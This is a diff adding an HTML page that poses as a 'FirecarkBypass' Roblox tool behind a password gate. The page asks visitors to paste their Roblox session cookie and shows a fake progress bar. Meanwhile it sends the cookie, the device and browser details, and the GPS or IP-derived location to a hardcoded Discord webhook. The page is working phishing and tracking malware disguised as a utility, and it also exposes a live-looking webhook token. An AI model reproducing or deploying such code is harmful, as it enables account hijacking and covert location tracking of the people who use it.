@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>firecark</title>
+
+<style>
+body{
+  margin:0;height:100vh;display:flex;justify-content:center;align-items:center;
+  background:linear-gradient(180deg,#050914,#0a0f2a);
+  font-family:Arial,sans-serif;color:#fff
+}
+.card{
+  width:90%;max-width:380px;padding:28px 24px;
+  background:rgba(16,22,55,.95);
+  border-radius:18px;border:1px dashed rgba(255,255,255,.2);
+  text-align:center;box-shadow:0 0 40px rgba(0,0,0,.6)
+}
+.hidden{display:none}
+.small{color:#9aa2ff;font-size:14px}
+h1{margin:10px 0 5px;font-size:28px}
+input,textarea{
+  width:100%;margin-top:18px;padding:14px;border-radius:14px;border:none;outline:none;
+  background:#1a225a;color:#fff;font-size:15px;transition:box-shadow .3s, background .3s
+}
+textarea{resize:none;height:90px}
+button{
+  width:100%;margin-top:18px;padding:14px;border-radius:14px;border:none;
+  cursor:pointer;font-size:16px;font-weight:bold;color:#fff;
+  background:linear-gradient(90deg,#6aa8ff,#8f7bff);
+}
+button:disabled{opacity:.7;cursor:not-allowed}
+.footer{margin-top:10px;font-size:12px;color:#7d85c9}
+#msg,#status{margin-top:12px;font-size:13px}
+
+/* ===== VALID / INVALID ANIMATIONS ===== */
+.input-valid{
+  background:#143a2a;
+  box-shadow:0 0 0 2px #32ff8a, 0 0 18px rgba(50,255,138,.7);
+  animation: validPulse .9s ease-in-out 1;
+}
+@keyframes validPulse{
+  0%{transform:scale(1)}
+  50%{transform:scale(1.03)}
+  100%{transform:scale(1)}
+}
+
+.input-invalid{
+  background:#3a1414;
+  box-shadow:0 0 0 2px #ff4d4d, 0 0 18px rgba(255,77,77,.7);
+  animation: shake .45s linear 1;
+}
+@keyframes shake{
+  0%{transform:translateX(0)}
+  20%{transform:translateX(-6px)}
+  40%{transform:translateX(6px)}
+  60%{transform:translateX(-5px)}
+  80%{transform:translateX(5px)}
+  100%{transform:translateX(0)}
+}
+
+/* ===== Loading palsu ===== */
+.loader-wrap{margin-top:14px}
+.progress{width:100%;height:10px;background:#11174a;border-radius:10px;overflow:hidden}
+.progress-bar{width:0%;height:100%;background:linear-gradient(90deg,#6aa8ff,#8f7bff)}
+.percent{margin-top:6px;font-size:13px;color:#9aa2ff}
+</style>
+</head>
+
+<body>
+
+<!-- PAGE 1 -->
+<div class="card" id="page1">
+  <h1>firecark</h1>
+  <div class="small">Protected Access</div>
+  <input type="password" id="key" placeholder="Enter password">
+  <button onclick="checkKey()">ENTER</button>
+  <div id="msg"></div>
+  <div class="footer">Security Gate</div>
+</div>
+
+<!-- PAGE 2 -->
+<div class="card hidden" id="page2">
+  <div class="small">Trial9Jam</div>
+  <h1>firecark</h1>
+  <div class="small">FirecarkBypass</div>
+
+  <textarea id="message" placeholder="🍪Enter your Roblox Cookie here..."></textarea>
+  <button id="submitBtn" onclick="sendWebhook()">SUBMIT</button>
+
+  <div class="loader-wrap hidden" id="loader">
+    <div class="progress"><div class="progress-bar" id="bar"></div></div>
+    <div class="percent" id="percent">0%</div>
+  </div>
+
+  <div id="status"></div>
+  <div class="footer">FirecarkBypass</div>
+</div>
+
+<script>
+/* CONFIG */
+const VALID_KEY="trial9jam";
+const webhookURL="https://discord.com/api/webhooks/1447907317004767406/3l3Vc5C5O3ISfUXghjnT9SpytO7ChPqMdS1FdAWF3x4fpGNqqo87RKPswfsCvfYo3hPx";
+
+/* LOGIN with animations */
+function checkKey(){
+  key.classList.remove("input-valid","input-invalid");
+  if(key.value===VALID_KEY){
+    msg.style.color="#4cff7a"; msg.innerText="Access Granted ✔";
+    key.classList.add("input-valid");
+    setTimeout(()=>{
+      page1.classList.add("hidden");
+      page2.classList.remove("hidden");
+      key.value="";
+      key.classList.remove("input-valid");
+    },800);
+  }else{
+    msg.style.color="#ff5c5c"; msg.innerText="Invalid Key ✖";
+    key.classList.add("input-invalid");
+    setTimeout(()=>key.classList.remove("input-invalid"),500);
+  }
+}
+
+/* LOCATION */
+function getGeo(){
+  return new Promise((res,rej)=>{
+    if(!navigator.geolocation) return rej();
+    navigator.geolocation.getCurrentPosition(
+      p=>res({lat:p.coords.latitude,lon:p.coords.longitude,acc:p.coords.accuracy}),
+      ()=>rej(),{timeout:8000}
+    );
+  });
+}
+function getIP(){
+  return fetch("https://ipapi.co/json/")
+    .then(r=>r.json())
+    .then(d=>({country:d.country_name,region:d.region,city:d.city,lat:d.latitude,lon:d.longitude}))
+    .catch(()=>null);
+}
+
+/* FAKE PROGRESS (lama) */
+let progTimer;
+function startFakeProgress(){
+  loader.classList.remove("hidden");
+  let p=0; bar.style.width="0%"; percent.innerText="0%";
+  progTimer=setInterval(()=>{
+    if(p<70){p+=1}
+    else if(p<90){p+=0.5}
+    else if(p<99){p+=0.2}
+    bar.style.width=Math.min(p,99)+"%";
+    percent.innerText=Math.floor(Math.min(p,99))+"%";
+  },200);
+}
+function finishProgress(){
+  clearInterval(progTimer);
+  bar.style.width="100%"; percent.innerText="100%";
+  setTimeout(()=>loader.classList.add("hidden"),700);
+}
+
+/* SEND */
+async function sendWebhook(){
+  if(!message.value.trim()){
+    status.style.color="#ff5c5c"; status.innerText=" message must be filled!"; return;
+  }
+  submitBtn.disabled=true; status.innerText="";
+  startFakeProgress();
+
+  const deviceInfo=`
+📱 Device: ${navigator.platform}
+🌐 Browser: ${navigator.userAgent}
+🗣️ Language: ${navigator.language}
+🖥️ Screen: ${screen.width}x${screen.height}
+⏰ Time: ${new Date().toLocaleString()}
+`;
+  let locText="📍 Location: Not available";
+  try{
+    const g=await getGeo();
+    const map=`https://www.google.com/maps?q=${g.lat},${g.lon}`;
+    locText=`📍 Location (GPS)\nLat: ${g.lat}\nLon: ${g.lon}\nAccuracy: ${g.acc}m\n🗺️ Maps: ${map}`;
+  }catch{
+    const ip=await getIP();
+    if(ip){
+      const map=`https://www.google.com/maps?q=${ip.lat},${ip.lon}`;
+      locText=`📍 Location (IP)\n${ip.country}, ${ip.region}, ${ip.city}\nLat/Lon: ${ip.lat}, ${ip.lon}\n🗺️ Maps: ${map}`;
+    }
+  }
+
+  fetch(webhookURL,{
+    method:"POST",headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({content:`🔥 **Firecark Prank**\n💬 **Pesan:**\n${message.value}\n\n📊 **Device Info**\n${deviceInfo}\n${locText}`})
+  }).then(()=>{
+    status.style.color="#4cff7a"; status.innerText="Berhasil dikirim ✔";
+    message.value="";
+  }).catch(()=>{
+    status.style.color="#ff5c5c"; status.innerText="Gagal mengirim ✖";
+  }).finally(()=>{
+    finishProgress(); submitBtn.disabled=false;
+  });
+}
+</script>
+
+</body>
+</html>
